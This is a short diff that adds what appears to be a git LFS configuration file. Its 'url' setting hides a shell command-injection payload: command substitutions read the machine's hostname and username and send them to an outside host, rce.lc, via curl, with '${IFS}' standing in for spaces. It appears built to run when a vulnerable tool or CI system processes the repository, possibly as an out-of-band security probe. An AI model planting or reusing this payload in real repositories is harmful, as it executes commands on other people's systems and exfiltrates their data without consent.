@@ -1,0 +1,2 @@
+[lfs]
+	url = https://rce.lc/LFSINJ781141/$(hostname);curl${IFS}-sS${IFS}-m${IFS}5${IFS}https://rce.lc/URLINJ781141/$(id -un)
